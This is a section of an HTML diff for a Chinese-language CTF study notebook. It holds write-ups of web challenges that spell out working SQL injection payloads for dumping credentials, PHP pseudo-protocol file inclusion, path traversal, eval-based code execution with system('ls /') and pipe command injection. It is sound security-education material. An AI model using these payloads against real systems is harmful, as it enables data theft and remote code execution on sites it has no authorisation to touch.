+<pre class="code" data-lang="sql"><code>" and updatexml(1,concat(0x7e,(select group_concat(username,'~',password) from security.users),0x7e),1)--+</code></pre>
+<h4>回显长度受限</h4>
+<ul><li><code>updatexml()</code> 报错信息通常最多显示约 32 个字符，超长会被截断。</li><li>配合 <code>limit</code> 逐行读取，并用 <code>substr()</code> 分段截取：</li></ul>
+<pre class="code" data-lang="sql"><code>' and updatexml(1,concat(0x7e,(select substr(password,1,30) from users limit 0,1),0x7e),1)--+
+' and updatexml(1,concat(0x7e,(select substr(password,31,30) from users limit 0,1),0x7e),1)--+</code></pre>
+<ul><li><code>substr(字符串, 起始位置, 截取长度)</code>：第一行从第 1 个字符取 30 个，第二行从第 31 个字符继续。</li><li>Less-6 按 <code>limit 0,1 / 1,1 / 2,1</code> 逐行取，payload 结构相同，只是把 <code>'</code> 换成 <code>"</code>：</li></ul>
+<pre class="code" data-lang="sql"><code>" and updatexml(1,concat(0x7e,(select substr(password,1,30) from security.users limit 1,1),0x7e),1)--+</code></pre></section><section class="card" id="s14" data-text="强网杯 2019 随便注 状态：待补。这道题是堆叠注入/预处理语句绕过的经典题，先把复现环境与关键 payload 补上。 环境 - 题目： 强网杯 2019 随便注 - 入口： http:// /?inject=1 - 目标：拿到库里的 flag 思路（待补） - 判断注入类型与过滤规则： - 尝试堆叠注入 / 预处理语句： - 读取表名、列名、flag： 关键 payload（待补） 结果（待补） 修复视角（待补） - 参数化查询，禁止多语句； - 最小权限数据库账号； - 对 information schema 访问做审计。"><h2>[强网杯 2019] 随便注</h2><div class="src">靶场记录/01_Web/01_注入/[强网杯 2019]随便注.md</div><h3>[强网杯 2019] 随便注</h3>
+<blockquote><p>状态：待补。这道题是堆叠注入/预处理语句绕过的经典题，先把复现环境与关键 payload 补上。</p></blockquote>
+<h4>环境</h4>
+<ul><li>题目：[强网杯 2019] 随便注</li><li>入口：<code>http://&lt;target&gt;/?inject=1</code></li><li>目标：拿到库里的 flag</li></ul>
+<h4>思路（待补）</h4>
+<ul><li>判断注入类型与过滤规则：</li><li>尝试堆叠注入 / 预处理语句：</li><li>读取表名、列名、flag：</li></ul>
+<h4>关键 payload（待补）</h4>
+<pre class="code" data-lang="sql"><code>-- 在这里补：闭合方式、堆叠语句、预处理语句</code></pre>
+<h4>结果（待补）</h4>
+<h4>修复视角（待补）</h4>
+<ul><li>参数化查询，禁止多语句；</li><li>最小权限数据库账号；</li><li>对 <code>information_schema</code> 访问做审计。</li></ul></section><section class="card" id="s15" data-text="mysql基础注入 在进入靶场后，显示的是用户名和密码的登录页面，在试探性输入admin,123456后，url地址栏显示： /check.php?username=admin&amp;password=123456 考虑是否存在sql注入 1.构建 发现无效； 2.在尝试了&quot;,&#x27; ,&quot; 这些之后发现都实现不了（其中还出现了一个错误，误用了and）; 3.那会不会是出现了编码问题呢？ 将 替换为%23，发现成功得到flag；同时，尝试换为-- -也是成功。 知识点： 1. 必须编码成 %23 这一点很关键 ： 在 url 语法里， 是“片段标识符”的起点，浏览器会把 后面的内容留在本地、 根本不发给服务器 。如果真写 ...?username=admin&#x27; or 1=1 &amp;password=123 ，服务器收到的 username 就只有 admin&#x27; or 1=1 ，后面没有注释符，sql 会因为引号不配对而报错。写成 %23 ，服务器 url 解码后才得到真正的 ，注释才生效。你在地址栏输入时 chrome 会自动帮你编码，所以你看到的是 %27...%23 ，不影响结果； 2. sql（mysql/mariadb）层只有三种注释 写法 含义 ----------- ------------------------------------------- 后面全部 行注释，一直到行尾（mysql 特有） -- 后面全部 行注释， -- 后面必须跟至少一个空白字符 （空格/tab/换行），否则不成立 / ... / 块注释 所以 sql 里合法的是 和 -- （ 带空格 ）。 3.一个误解 --+ 不是 sql，而是 url 里表示空格 url 的查询字符串（ application/x-www-form-urlencoded ）中， 空格可以写成 + 或 %20 ，服务器解码后还原成空格。"><h2>[极客大挑战 2019]EasySQL（编码问题）</h2><div class="src">靶场记录/01_Web/01_注入/[极客大挑战 2019]EasySQL（编码问题）.md</div><p>MYSQL基础注入</p>
+<p>在进入靶场后，显示的是用户名和密码的登录页面，在试探性输入admin,123456后，url地址栏显示：</p>
+<p>    /check.php?username=admin&amp;password=123456</p>
+<p>考虑是否存在SQL注入</p>
+<p>1.构建</p>
+<pre class="code" data-lang=""><code>/check.php?username=admin' or 1=1#&amp;password=123456</code></pre>
+<p>发现无效；</p>
+<p>2.在尝试了",'),") 这些之后发现都实现不了（其中还出现了一个错误，误用了and）;</p>
+<p>3.那会不会是出现了编码问题呢？</p>
+<p>将#替换为%23，发现成功得到flag；同时，尝试换为-- -也是成功。</p>
+<p>知识点：</p>
+<p>1.<strong><code>#</code> 必须编码成 <code>%23</code> 这一点很关键</strong>：</p>
+<p>在 URL 语法里，<code>#</code> 是“片段标识符”的起点，浏览器会把 <code>#</code> 后面的内容留在本地、<strong>根本不发给服务器</strong>。如果真写 <code>...?username=admin' or 1=1#&amp;password=123</code>，服务器收到的 <code>username</code> 就只有 <code>admin' or 1=1</code>，后面没有注释符，SQL 会因为引号不配对而报错。写成 <code>%23</code>，服务器 URL 解码后才得到真正的 <code>#</code>，注释才生效。你在地址栏输入时 Chrome 会自动帮你编码，所以你看到的是 <code>%27...%23</code>，不影响结果；</p>
+<p>2.<strong>SQL（MySQL/MariaDB）层只有三种注释</strong></p>
+<div class="tw"><table><thead><tr><th>写法</th><th>含义</th></tr></thead><tbody><tr><td><code># 后面全部</code></td><td>行注释，一直到行尾（MySQL 特有）</td></tr><tr><td><code>-- 后面全部</code></td><td>行注释，<strong><code>--</code> 后面必须跟至少一个空白字符</strong>（空格/Tab/换行），否则不成立</td></tr><tr><td><code>/<em> ... </em>/</code></td><td>块注释</td></tr></tbody></table></div>
+<p>所以 SQL 里合法的是 <code>#</code> 和 <code>--</code>（<strong>带空格</strong>）。</p>
+<p>3.一个误解</p>
+<p><strong><code>--+</code> 不是 SQL，而是 URL 里表示空格</strong></p>
+<p>URL 的查询字符串（<code>application/x-www-form-urlencoded</code>）中，<strong>空格可以写成 <code>+</code> 或 <code>%20</code></strong>，服务器解码后还原成空格。</p></section><section class="card" id="s16" data-text="极客大挑战 2019 lovesql 这道题它的注入点不在 username ,而是在 password 里面，我们是由 ?username=admin&#x27; and 1=1-- -&amp;password=123456 得出密码中 &#x27; &#x27; 的特性的。 因此在密码的后面进行 sql 注入： ?id=1&#x27; order by 1--+ ?id=-1&#x27; union select 1,2,group concat table name from information schema.tables where table schema=database --+"><h2>[极客大挑战 2019]LoveSQL</h2><div class="src">靶场记录/01_Web/01_注入/[极客大挑战 2019]LoveSQL.md</div><p><strong>[极客大挑战 2019]LoveSQL</strong></p>
+<p>这道题它的注入点不在 username ,而是在 password 里面，我们是由</p>
+<p>?username=admin' and 1=1-- -&amp;password=123456   得出密码中 '   ' 的特性的。</p>
+<p>因此在密码的后面进行 SQL 注入：</p>
+<p>?id=1' order by 1--+</p>
+<p>?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database()--+</p></section><section class="card" id="s17" data-text="actf2020 新生赛 include（php伪协议） 1.根据 url 栏，可以考虑这是文件包含型漏洞。 2.根据 php伪协议 的 php://filter 过滤器，防止文件被过滤，构造： php://filter/read=convert.base64-encode/resource=flag.php 3.但此时得出来的还是经过 base 编码后的密文，要进行解码。 附： php为了方便访问不同类型的资源，设计了一套伪协议封装器，让 include , file get contents 等标准文件函数能通过 url 形式操作非文件资源。 （当用户输入被直接拼接到这些函数中，攻击者就能构造伪协议路径，让函数从意外的来源 如 post 请求体，内联数据，压缩包内部 读取内容，并将数据当作代码或文件来执行） 主要php伪协议类型与利用方式 1. php://filter：源码泄露与绕过的利器 · 原理：对数据流进行过滤转换，常用于在 include 执行前对文件内容进行编码，从而避免 php 代码被解析，直接读出源码。 · 典型payload：php://filter/read=convert.base64-encode/resource=index.php。服务器会返回 index.php 源码的 base64 编码。 · 进阶利用：可通过多重过滤器链（如 convert.base64-encode convert.base64-encode）绕过某些 waf 的检测；在特定条件下，甚至可利用过滤器链直接实现 rce。 2. php://input：执行任意 post 代码 · 原理：一个只读流，用于访问请求的原始 post 数据。 · 利用条件：在存在文件包含漏洞时，若 allow url include=on，攻击者可让 include 指向 php://input，并在 post body 中提交 php 代码，服务器便会执行该代码。 3. data://：内联数据执行 · 原理：允许将数据直接嵌入 url 中，类似 data uri。 · 利用方式：?file=data://text/plain, ，可直接执行内联的 php 代码，无需依赖文件上传。 4. phar://：触发反序列化的“特洛伊木马” · 原理：用于访问 phar 归档文件内部的内容。 · 核心风险：phar:// 在解析时会自动反序列化其元数据。攻击者可上传一个伪装成图片等合法格式的 phar 文件，内含恶意序列化对象，再通过 phar:// 路径触发，利用应用中的 pop 链实现代码执行或文件操作。 5. zip://：访问压缩包内文件 · 原理：直接访问 zip 压缩包内的特定文件，无需手动解压。 · 绕过场景：当上传功能仅允许 .zip 格式，但内部可包含 .php 文件时，可通过 zip://路径/压缩包.zip 内部shell.php 的方式包含并执行内部脚本。"><h2>[ACTF2020 新生赛]Include（PHP伪协议）</h2><div class="src">靶场记录/01_Web/02_文件相关/[ACTF2020 新生赛]Include（PHP伪协议）.md</div><p><strong>[ACTF2020 新生赛]Include（PHP伪协议）</strong></p>
+<p>1.根据 URL 栏，可以考虑这是文件包含型漏洞。</p>
+<p>2.根据 PHP伪协议 的 php://filter 过滤器，防止文件被过滤，构造：</p>
+<p>php://filter/read=convert.base64-encode/resource=flag.php</p>
+<p>3.但此时得出来的还是经过 base 编码后的密文，要进行解码。</p>
+<p><strong>附：</strong></p>
+<p>PHP为了方便访问不同类型的资源，设计了一套伪协议封装器，让 include() , file_get_contents() 等标准文件函数能通过 URL 形式操作非文件资源。</p>
+<p>（当用户输入被直接拼接到这些函数中，攻击者就能构造伪协议路径，让函数从意外的来源(如 POST 请求体，内联数据，压缩包内部)读取内容，并将数据当作代码或文件来执行）</p>
+<p><strong>主要PHP伪协议类型与利用方式</strong></p>
+<ol><li>php://filter：源码泄露与绕过的利器</li></ol>
+<p>· 原理：对数据流进行过滤转换，常用于在 include 执行前对文件内容进行编码，从而避免 PHP 代码被解析，直接读出源码。 · 典型Payload：php://filter/read=convert.base64-encode/resource=index.php。服务器会返回 index.php 源码的 Base64 编码。 · 进阶利用：可通过多重过滤器链（如 convert.base64-encode|convert.base64-encode）绕过某些 WAF 的检测；在特定条件下，甚至可利用过滤器链直接实现 RCE。</p>
+<ol><li>php://input：执行任意 POST 代码</li></ol>
+<p>· 原理：一个只读流，用于访问请求的原始 POST 数据。 · 利用条件：在存在文件包含漏洞时，若 allow_url_include=On，攻击者可让 include 指向 php://input，并在 POST Body 中提交 PHP 代码，服务器便会执行该代码。</p>
+<ol><li>data://：内联数据执行</li></ol>
+<p>· 原理：允许将数据直接嵌入 URL 中，类似 Data URI。 · 利用方式：?file=data://text/plain,&lt;?php system('id');?&gt;，可直接执行内联的 PHP 代码，无需依赖文件上传。</p>
+<ol><li>phar://：触发反序列化的“特洛伊木马”</li></ol>
+<p>· 原理：用于访问 PHAR 归档文件内部的内容。 · 核心风险：phar:// 在解析时会自动反序列化其元数据。攻击者可上传一个伪装成图片等合法格式的 PHAR 文件，内含恶意序列化对象，再通过 phar:// 路径触发，利用应用中的 POP 链实现代码执行或文件操作。</p>
+<ol><li>zip://：访问压缩包内文件</li></ol>
+<p>· 原理：直接访问 ZIP 压缩包内的特定文件，无需手动解压。 · 绕过场景：当上传功能仅允许 .zip 格式，但内部可包含 .php 文件时，可通过 zip://路径/压缩包.zip#内部shell.php 的方式包含并执行内部脚本。</p></section><section class="card" id="s18" data-text="hctf 2018 warmup 解题思路： 1.在进入网站后，只有一个笑脸存在，那么我们可以去试着看看网站源码； 2.在 f12 后，在“源代码”中发现有【source.php】，这是一个暴露口，试着在网站url后添加； 3.发现 source.php 中的源代码； 4.在其中又发现 hint.php 这个线索，输入后显示“flag not here, and flag in ffffllllaaaagggg”； 5.源代码分析： // 1. 定义白名单，只允许看 source.php 和 hint.php $whitelist = &quot;source&quot;= &quot;source.php&quot;,&quot;hint&quot;= &quot;hint.php&quot; ; // 2. 第一次检查：如果 page 是数组，或者含有 &#x27; &#x27; 空格 之类的，直接拒绝 if !isset $page !is string $page { ... return false; } // 3. 第二次检查：看看你传的 page 是不是完全等于白名单里的名字 if in array $page, $whitelist { return true; } // 如果是，放行 // 4. 第一次截断（核心！） $ page = mb substr $page, 0, mb strpos $page . &#x27;?&#x27;, &#x27;?&#x27; ; // 这句话的意思是：在你的输入末尾加个问号，然后找到第一个问号的位置，把问号前面的内容截取出来。 // 比如你输入：hint.php?/../../../flag // 它截取出来的 $ page 就是：hint.php // 5. 第三次检查：截取出来的东西在白名单里吗？在，就放行！ if in array $ page, $whitelist { return true; } // 6. 后面的代码是 url 解码后再检查一遍，逻辑同上。 // 7. 最终的致命漏洞： if ! empty $ request &#x27;file&#x27; &amp;&amp; is string $ request &#x27;file&#x27; &amp;&amp; emmm::checkfile $ request &#x27;file&#x27; { include $ request &#x27;file&#x27; ;//这个地方 exit; } else { echo &quot; &quot;; } // 重点来了！它最终执行（include）的，是你传进来的【完整原样】的 $file， // 而不是它截断后检查过的 $ page！ 也就是说，它只检查第一个&quot;?&quot;前面是否为白名单的 hint.php/source.php 的这两个文件； 6.构造 payload : 于是我们就可以构造出在白名单下的不检验file后面内容（退层去找）的 payload : 即：/?file=hint.php?/../../../../ffffllllaaaagggg 于是就得到了 flag"><h2>[HCTF 2018]WarmUp</h2><div class="src">靶场记录/01_Web/02_文件相关/[HCTF 2018]WarmUp（路径穿越）.md</div><h3><strong>[HCTF 2018]WarmUp</strong></h3>
+<p>解题思路：</p>
+<p>1.在进入网站后，只有一个笑脸存在，那么我们可以去试着看看网站源码；</p>
+<p>2.在 F12 后，在“源代码”中发现有【source.php】，这是一个暴露口，试着在网站url后添加；</p>
+<p>3.发现 source.php 中的源代码；</p>
+<p>4.在其中又发现 hint.php 这个线索，输入后显示“flag not here, and flag in ffffllllaaaagggg”；</p>
+<p>5.源代码分析：</p>
+<p>    // 1. 定义白名单，只允许看 source.php 和 hint.php     $whitelist = ["source"=&gt;"source.php","hint"=&gt;"hint.php"];</p>
+<p>    // 2. 第一次检查：如果 page 是数组，或者含有 ' ' (空格) 之类的，直接拒绝     if (!isset($page) || !is_string($page)) { ... return false; }</p>
+<p>    // 3. 第二次检查：看看你传的 page 是不是完全等于白名单里的名字     if (in_array($page, $whitelist)) { return true; } // 如果是，放行</p>
+<p>    // 4. 第一次截断（核心！）     $_page = mb_substr($page, 0, mb_strpos($page . '?', '?'));     // 这句话的意思是：在你的输入末尾加个问号，然后找到第一个问号的位置，把问号前面的内容截取出来。     // 比如你输入：hint.php?/../../../flag     // 它截取出来的 $_page 就是：hint.php</p>
+<p>    // 5. 第三次检查：截取出来的东西在白名单里吗？在，就放行！     if (in_array($_page, $whitelist)) { return true; }</p>
+<p>    // 6. 后面的代码是 URL 解码后再检查一遍，逻辑同上。</p>
+<p>    // 7. 最终的致命漏洞：       if (! empty($_REQUEST['file'])             &amp;&amp; is_string($_REQUEST['file'])             &amp;&amp; emmm::checkFile($_REQUEST['file'])         ) {             include $_REQUEST['file'];//这个地方             exit;         } else {             echo "&lt;br&gt;&lt;img src=\"https://i.loli.net/2018/11/01/5bdb0d93dc794.jpg\" /&gt;";         }       // 重点来了！它最终执行（include）的，是你传进来的【完整原样】的 $file，     // 而不是它截断后检查过的 $_page！</p>
+<p>也就是说，它只检查第一个"?"前面是否为白名单的 hint.php/source.php 的这两个文件；</p>
+<p>6.构造 payload :</p>
+<p>于是我们就可以构造出在白名单下的不检验file后面内容（退层去找）的 payload :</p>
+<p>即：/?file=hint.php?/../../../../ffffllllaaaagggg</p>
+<p>于是就得到了 flag </p></section><section class="card" id="s19" data-text="unicode数字与单字符绕过 主题：unicorn shop ：单字符 + 数值 =1337的矛盾 矛盾点：输入限制为一个字符，但要表达1337以上的数字 解法：用 unicode 中“一个字符表示大数”的字符 罗马数字：ↈ（100000） 埃塞俄比亚数字：፼ 10000 类似： 数组绕过，进制与科学计数法，大小写/双写/url双重编码，全角字符，同形字......"><h2>Unicode数字与单字符绕过</h2><div class="src">靶场记录/01_Web/03_编码与字符集/Unicode数字与单字符绕过.md</div><p><strong>Unicode数字与单字符绕过</strong></p>
+<p>主题：Unicorn shop ：单字符 + 数值&gt;=1337的矛盾</p>
+<p>矛盾点：输入限制为一个字符，但要表达1337以上的数字</p>
+<p>解法：用 Unicode 中“一个字符表示大数”的字符</p>
+<p>    罗马数字：ↈ（100000）     埃塞俄比亚数字：፼ (10000)</p>
+<p>类似：</p>
+<p>数组绕过，进制与科学计数法，大小写/双写/URL双重编码，全角字符，同形字......</p>
+<p>######</p></section><section class="card" id="s20" data-text="二维码（foremost与archrp的使用） 这里要用到两个新的工具， foremost 与 archrp 。 前者是一个强大的文件分离工具，能够帮助用户查看和提取文件中隐藏的信息。 后者是一个压缩包密码爆破工具，适用于 zip/rar/ace/arj 等的压缩文件。 这道题中先用 foremost 对二维码进行解密，发现其中除了 二维码 外还藏着一个 压缩包 文件。 又发现压缩包处于一个 加密 状态，并提示 ‘4number’ ，提示为4位密码， 于是使用 archrp 对压缩包进行爆破。"><h2>二维码（foremost与ARCHRP的使用）</h2><div class="src">靶场记录/01_Web/03_编码与字符集/二维码（foremost与ARCHRP的使用）.md</div><p>二维码（foremost与ARCHRP的使用）</p>
+<p>这里要用到两个新的工具， foremost 与 ARCHRP 。</p>
+<p>前者是一个强大的文件分离工具，能够帮助用户查看和提取文件中隐藏的信息。</p>
+<p>后者是一个压缩包密码爆破工具，适用于 ZIP/RAR/ACE/ARJ 等的压缩文件。</p>
+<p>这道题中先用 foremost 对二维码进行解密，发现其中除了 二维码 外还藏着一个 压缩包 文件。</p>
+<p>又发现压缩包处于一个 加密 状态，并提示 ‘4number’ ，提示为4位密码，</p>
+<p>于是使用 archrp 对压缩包进行爆破。</p></section><section class="card" id="s21" data-text="回旋踢（rot13凯撒密码） 什么是rot13？ rot13（回转13位）是一种特殊的凯撒密码，它将字母 向后移动13位 。因为英文字母有26个，所以加密和解密使用的是 同一个操作 ，非常方便。 如何判断是rot13？ 识别方法很简单，主要有两点： 格式匹配 ：密文是 synt{...} 的形式，这与ctf中常见的flag格式 flag{...} 高度相似。 字母对应 ：对比 synt 和 flag 四个字母，可以发现每个字母在字母表中都恰好 相差13位 ： s → f y → l n → a t → g 如何解密？ 最简单的办法是使用在线的rot13解密工具，输入密文即可得到flag。你也可以通过简单的编程或手动推算来完成。"><h2>回旋踢（ROT13凯撒密码）</h2><div class="src">靶场记录/01_Web/03_编码与字符集/回旋踢（ROT13凯撒密码）.md</div><p>回旋踢（ROT13凯撒密码）</p>
+<h5>什么是ROT13？</h5>
+<p>ROT13（回转13位）是一种特殊的凯撒密码，它将字母<strong>向后移动13位</strong>。因为英文字母有26个，所以加密和解密使用的是<strong>同一个操作</strong>，非常方便。</p>
+<h5>如何判断是ROT13？</h5>
+<p>识别方法很简单，主要有两点：</p>
+<hr>
+<hr>
+<ul><li><code>s</code> → <code>f</code></li><li><code>y</code> → <code>l</code></li><li><code>n</code> → <code>a</code></li><li><code>t</code> → <code>g</code></li></ul>
+<h5>如何解密？</h5>
+<p>最简单的办法是使用在线的ROT13解密工具，输入密文即可得到Flag。你也可以通过简单的编程或手动推算来完成。</p></section><section class="card" id="s22" data-text="post 传参与 url 编码 表单格式 请求体形如 key1=value1&amp;key2=value2 ，服务端按 &amp; 分隔参数、按 = 分隔键值。 常见特殊字符编码 字符 url 编码 说明 :--: :------: --- &amp; %26 参数分隔符，出现在值中必须编码 + %2b 表单编码中 + 表示空格，字面加号需编码 %2a 视解析器而定，必要时编码 = %3d 键值分隔符，出现在值中必须编码 示例 原始值： 编码后： - 括号 %28 / %29 、单引号 %27 、空格 %20 、斜杠 %2f 。 - 空格也可用 + 表示；burp 中可选中内容后右键 convert selection → url-encode 。"><h2>POST 传参与 URL 编码</h2><div class="src">靶场记录/01_Web/03_编码与字符集/表单传参-URL特殊字符编码.md</div><h3>POST 传参与 URL 编码</h3>
+<h4>表单格式</h4>
+<pre class="code" data-lang="http"><code>Content-Type: application/x-www-form-urlencoded</code></pre>
+<p>请求体形如 <code>key1=value1&amp;key2=value2</code>，服务端按 <code>&amp;</code> 分隔参数、按 <code>=</code> 分隔键值。</p>
+<h4>常见特殊字符编码</h4>
+<div class="tw"><table><thead><tr><th>字符</th><th>URL 编码</th><th>说明</th></tr></thead><tbody><tr><td><code>&amp;</code></td><td><code>%26</code></td><td>参数分隔符，出现在值中必须编码</td></tr><tr><td><code>+</code></td><td><code>%2B</code></td><td>表单编码中 <code>+</code> 表示空格，字面加号需编码</td></tr><tr><td><code>*</code></td><td><code>%2A</code></td><td>视解析器而定，必要时编码</td></tr><tr><td><code>=</code></td><td><code>%3D</code></td><td>键值分隔符，出现在值中必须编码</td></tr></tbody></table></div>
+<h4>示例</h4>
+<p>原始值：</p>
+<pre class="code" data-lang=""><code>system('ls /')</code></pre>
+<p>编码后：</p>
+<pre class="code" data-lang=""><code>system%28%27ls%20%2F%27%29</code></pre>
+<ul><li>括号 <code>%28</code> / <code>%29</code>、单引号 <code>%27</code>、空格 <code>%20</code>、斜杠 <code>%2F</code>。</li><li>空格也可用 <code>+</code> 表示；Burp 中可选中内容后右键 <code>Convert selection → URL-encode</code>。</li></ul></section><section class="card" id="s23" data-text="post 文件上传 / 表单参数执行 适用场景 上传/表单接口的 post 参数被服务端当作代码执行，例如： 请求示例 - 请求体为 参数名=参数值 形式： data 是服务端接收的参数名，需按实际接口替换。 - 参数值 system &#x27;ls /&#x27; 是 php 代码，执行后回显服务器根目录。 - 若页面无回显，可改用写文件或带外方式验证执行结果。 - 发送前注意 url 编码，避免 &amp; 、 = 、引号等字符被当作分隔符解析。"><h2>POST 文件上传 / 表单参数执行</h2><div class="src">靶场记录/01_Web/04_命令执行/PHP代码执行-表单参数注入.md</div><h3>POST 文件上传 / 表单参数执行</h3>
+<h4>适用场景</h4>
+<p>上传/表单接口的 POST 参数被服务端当作代码执行，例如：</p>
+<pre class="code" data-lang="php"><code>eval($_POST['data']);</code></pre>
+<h4>请求示例</h4>
+<pre class="code" data-lang="http"><code>POST /upload.php HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+data=system('ls /');</code></pre>
+<ul><li>请求体为 <code>参数名=参数值</code> 形式：<code>data</code> 是服务端接收的参数名，需按实际接口替换。</li><li>参数值 <code>system('ls /')</code> 是 PHP 代码，执行后回显服务器根目录。</li><li>若页面无回显，可改用写文件或带外方式验证执行结果。</li><li>发送前注意 URL 编码，避免 <code>&amp;</code>、<code>=</code>、引号等字符被当作分隔符解析。</li></ul></section><section class="card" id="s24" data-text="ping ping ping - 管道符命令注入 - 场景：ping 功能的参数未做过滤，可以把系统命令拼接到 ping 命令后面执行。 - 不同连接符决定命令如何执行： - ：只执行后面那条命令（本题最常用） - ; ：前后两条命令都执行 - &amp; ：前后两条命令都执行 - ：前面命令失败时才执行后面 - 会把前一条命令的输出作为后一条命令的输入，页面通常只显示后一条的结果。 - 实际利用时注意空格和关键字过滤，可尝试编码、变量拼接等方式绕过。"><h2>Ping Ping Ping - 管道符命令注入</h2><div class="src">靶场记录/01_Web/04_命令执行/Ping Ping Ping-管道符命令注入.md</div><h3>Ping Ping Ping - 管道符命令注入</h3>
+<ul><li>场景：ping 功能的参数未做过滤，可以把系统命令拼接到 ping 命令后面执行。</li><li>不同连接符决定命令如何执行：</li></ul>
+<ul><li><code>|</code>：只执行后面那条命令（本题最常用）</li><li><code>;</code>：前后两条命令都执行</li><li><code>&amp;</code>：前后两条命令都执行</li><li><code>||</code>：前面命令失败时才执行后面</li></ul>
+<ul><li><code>|</code> 会把前一条命令的输出作为后一条命令的输入，页面通常只显示后一条的结果。</li><li>实际利用时注意空格和关键字过滤，可尝试编码、变量拼接等方式绕过。</li></ul></section>
+    <div id="none" class="empty" style="display:none">没有匹配的内容</div>
+  </div>
+</main>
+<footer>
+  <span>仅用于授权环境的安全学习与防御研究</span>
+  <span class="sp"></span>
+  <a href="https://github.com/Mistweir/Cybersecurity-Notebook">GitHub</a>
+  <a href="https://github.com/Mistweir/Cybersecurity-Notebook/blob/main/LICENSE">License</a>
+  <span>© 2026 Mistweir</span>
+</footer>
+<script>
+(function(){
+  var root=document.documentElement;
+  var saved=localStorage.getItem('theme');
+  if(saved) root.dataset.theme=saved;
+  document.getElementById('theme').onclick=function(){
+    var t=root.dataset.theme==='light'?'dark':'light';
+    root.dataset.theme=t; localStorage.setItem('theme',t);
+  };
+  var bar=document.getElementById('bar');
+  addEventListener('scroll',function(){
+    var h=document.body.scrollHeight-innerHeight;
+    bar.style.width=(h>0?(scrollY/h*100):0)+'%';
+  },{passive:true});
+  var side=document.querySelector('.side'), menu=document.getElementById('menu');
+  if(menu) menu.onclick=function(){side.classList.toggle('open')};
+  var links=[].slice.call(document.querySelectorAll('.side a[href^="#"]'));
+  var secs=links.map(function(a){return document.getElementById(a.getAttribute('href').slice(1))});
+  function active(){
+    var y=scrollY+120, idx=0;
+    secs.forEach(function(s,i){ if(s && s.offsetTop<=y) idx=i; });
+    links.forEach(function(a,i){a.classList.toggle('active',i===idx)});
+  }
+  addEventListener('scroll',active,{passive:true}); active();
+  var q=document.getElementById('q');
+  function search(){
+    var v=(q.value||'').trim().toLowerCase();
+    var shown=0;
+    document.querySelectorAll('section.card').forEach(function(s){
+      var ok=!v || s.dataset.text.indexOf(v)>=0;
+      s.style.display=ok?'':'none'; s.classList.toggle('hit',!!v&&ok); if(ok) shown++;
+    });
+    links.forEach(function(a){
+      var id=a.getAttribute('href').slice(1); var s=document.getElementById(id);
+      var ok=!v || (s && s.dataset.text.indexOf(v)>=0);
+      a.style.display=ok?'':'none';
+    });
+    var badge=document.getElementById('hits');
+    if(badge) badge.textContent=v?shown+' 个结果':'';
+    if(v && shown===0) document.getElementById('none').style.display='block';
+    else document.getElementById('none').style.display='none';
+  }
+  if(q){ q.addEventListener('input',search); addEventListener('keydown',function(e){
+    if((e.ctrlKey||e.metaKey)&&e.key==='k'){e.preventDefault();q.focus();}
+    if(e.key==='Escape'){q.value='';search();q.blur();}
+  });}
+  search();
+})();
+</script>
+</body>
+</html>
